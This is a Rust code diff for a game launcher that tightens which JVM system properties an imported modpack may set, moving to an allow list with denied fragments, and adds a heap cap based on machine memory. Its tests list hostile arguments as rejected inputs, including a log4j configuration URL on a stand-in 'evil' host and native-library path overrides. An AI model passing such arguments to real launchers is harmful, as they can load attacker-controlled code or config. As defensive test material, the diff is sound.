@@ -45,13 +45,19 @@ const XX_ALLOWED_PREFIXES: &[&str] = &[
     "UnlockExperimentalVMOptions", "HeapDumpOnOutOfMemoryError", "ExitOnOutOfMemoryError", "StringDeduplication", "AlwaysActAsServerClassMachine",
 ];
 
-/// System properties an imported pack must not set: they swap the class loader, the runtime's own
-/// security/boot/library settings, or the launcher's and the account system's private channels.
-const D_DENIED_PREFIXES: &[&str] = &[
-    "java.system.class.loader", "java.security", "java.home", "java.library.path", "java.class.path", "java.ext", "java.endorsed", "jdk.module",
-    "jdk.attach", "sun.boot", "sun.java.command", "user.", "os.", "litoral.", "authlibinjector.", "jdk.internal", "java.io.tmpdir", "javax.net.ssl",
-    "jdk.tls", "https.proxy", "http.proxy", "socksProxy", "com.sun.management", "jdk.jfr", "java.rmi", "jna.", "org.lwjgl.librarypath", "org.lwjgl.util.Debug",
+/// System properties (`-Dkey=value`) an imported pack may set: only the knobs a legitimate modpack needs
+/// (loader tuning, text encoding, Java2D, network stack, locale). Everything else is dropped, notably
+/// anything that can load native code, swap logging/class-loading config or reach the launcher's private
+/// channels (`org.lwjgl.*libname`, `SharedLibraryExtractPath`, `log4j*.configurationFile`, `java.library.path`,
+/// `jna.*`, `java.util.logging.config.*`, `litoral.*`, `authlibinjector.*`...).
+const D_ALLOWED_PREFIXES: &[&str] = &["fml.", "forge.", "neoforge.", "net.minecraftforge.", "net.neoforged.", "sun.java2d.", "awt.", "java.awt."];
+const D_ALLOWED_EXACT: &[&str] = &[
+    "log4j2.formatMsgNoLookups", "file.encoding", "stdout.encoding", "stderr.encoding", "sun.stdout.encoding", "sun.stderr.encoding", "java.net.preferIPv4Stack",
+    "java.net.preferIPv6Addresses", "user.language", "user.country", "user.timezone", "sun.rmi.dgc.server.gcInterval", "sun.rmi.dgc.client.gcInterval",
+    "http.agent",
 ];
+/// Fragments that never belong in an allowed key, even under an allowed prefix.
+const D_DENIED_FRAGMENTS: &[&str] = &["libname", "librarypath", "classpath", "coremods", "agent", "extract", "config", "loader", "library"];
 
 /// Whether one JVM argument from a pack someone else made may be kept (see [`sanitize_imported`]).
 pub fn imported_arg_allowed(arg: &str) -> bool {
@@ -82,7 +88,8 @@ pub fn imported_arg_allowed(arg: &str) -> bool {
         let key = rest.split('=').next().unwrap_or_default();
         return !key.is_empty()
             && key.chars().all(|c| c.is_ascii_alphanumeric() || matches!(c, '.' | '_' | '-'))
-            && !D_DENIED_PREFIXES.iter().any(|p| key.to_ascii_lowercase().starts_with(&p.to_ascii_lowercase()));
+            && (D_ALLOWED_EXACT.contains(&key) || D_ALLOWED_PREFIXES.iter().any(|p| key.starts_with(p)))
+            && !D_DENIED_FRAGMENTS.iter().any(|f| key.to_ascii_lowercase().contains(f));
     }
     // Module-system switches that mods and Forge/Fabric rely on; the value is a plain module/package list.
     for pre in ["--add-opens=", "--add-exports=", "--add-reads=", "--add-modules=", "--enable-native-access="] {
@@ -113,6 +120,40 @@ pub fn sanitize_imported(args: &str) -> (Option<String>, Vec<String>) {
         }
     }
     ((!kept.is_empty()).then(|| kept.join(" ")), dropped)
+}
+
+/// [`sanitize_imported`] plus a RAM cap: an imported `-Xmx`/`-Xms`/`-Xmn` larger than the machine's memory
+/// (`total_ram_mb`, 0 = unknown) is dropped so the calculated heap applies instead, and it is listed in the dropped ones.
+pub fn sanitize_imported_for_ram(args: &str, total_ram_mb: u64) -> (Option<String>, Vec<String>) {
+    let (kept, mut dropped) = sanitize_imported(args);
+    let Some(kept) = kept else { return (None, dropped) };
+    if total_ram_mb == 0 {
+        return (Some(kept), dropped);
+    }
+    let mut out = Vec::new();
+    for t in parse_custom(&kept) {
+        let heap = ["-Xmx", "-Xms", "-Xmn"].iter().find_map(|p| t.strip_prefix(p));
+        match heap.and_then(heap_mb) {
+            Some(mb) if mb > total_ram_mb => dropped.push(t),
+            _ => out.push(t),
+        }
+    }
+    ((!out.is_empty()).then(|| out.join(" ")), dropped)
+}
+
+/// Size in MiB of a `-Xmx` style value (`4G`, `512M`, `1048576K`, bare digits = bytes).
+fn heap_mb(v: &str) -> Option<u64> {
+    let (num, unit) = match v.char_indices().last() {
+        Some((i, c)) if c.is_ascii_alphabetic() => (&v[..i], c.to_ascii_lowercase()),
+        _ => (v, 'b'),
+    };
+    let n: u64 = num.parse().ok()?;
+    Some(match unit {
+        'g' => n.saturating_mul(1024),
+        'm' => n,
+        'k' => n / 1024,
+        _ => n / 1_048_576,
+    })
 }
 
 /// Build the JVM flag list: memory, GC preset, then custom flags.
@@ -215,6 +256,32 @@ mod tests {
         }
         assert_eq!(sanitize_imported("-javaagent:x.jar"), (None, vec!["-javaagent:x.jar".to_string()]));
         assert_eq!(sanitize_imported("   "), (None, vec![]));
+    }
+
+    #[test]
+    fn imported_system_properties_are_allow_listed() {
+        for ok in ["-Dfml.readTimeout=90", "-Dforge.logging.console.level=info", "-Dlog4j2.formatMsgNoLookups=true", "-Dfile.encoding=UTF-8", "-Dsun.java2d.opengl=true", "-Djava.net.preferIPv4Stack=true", "-Duser.language=es"] {
+            assert!(imported_arg_allowed(ok), "{ok}");
+        }
+        for bad in [
+            "-Dorg.lwjgl.opengl.libname=C:/x.dll", "-Dorg.lwjgl.glfw.libname=x", "-Dorg.lwjgl.openal.libname=x", "-Dorg.lwjgl.system.SharedLibraryExtractPath=C:/x",
+            "-Dlog4j.configurationFile=https://evil/x.xml", "-Dlog4j2.configurationFile=x", "-Djava.library.path=C:/x", "-Djna.boot.library.path=x",
+            "-Djava.util.logging.config.file=x", "-Dorg.lwjgl.librarypath=x", "-Dlitoral.token=1", "-Dsun.boot.library.path=x", "-Dfml.coreMods.load=a.B", "-Dforge.agentpath=x",
+            "-Dsomething.else=1", "-D=x",
+        ] {
+            assert!(!imported_arg_allowed(bad), "{bad}");
+        }
+    }
+
+    #[test]
+    fn imported_heap_is_capped_to_the_machine() {
+        let (kept, dropped) = sanitize_imported_for_ram("-Xmx8G -Xms1G -XX:+UseG1GC -Xmx99999999G", 2048);
+        assert_eq!(kept.as_deref(), Some("-Xms1G -XX:+UseG1GC"));
+        assert_eq!(dropped, vec!["-Xmx8G".to_string(), "-Xmx99999999G".to_string()]);
+        assert_eq!(sanitize_imported_for_ram("-Xmx8G", 0).0.as_deref(), Some("-Xmx8G"));
+        assert_eq!(sanitize_imported_for_ram("-Xmx2G", 2048).0.as_deref(), Some("-Xmx2G"));
+        assert_eq!(heap_mb("512M"), Some(512));
+        assert_eq!(heap_mb("1048576K"), Some(1024));
     }
 
     #[test]
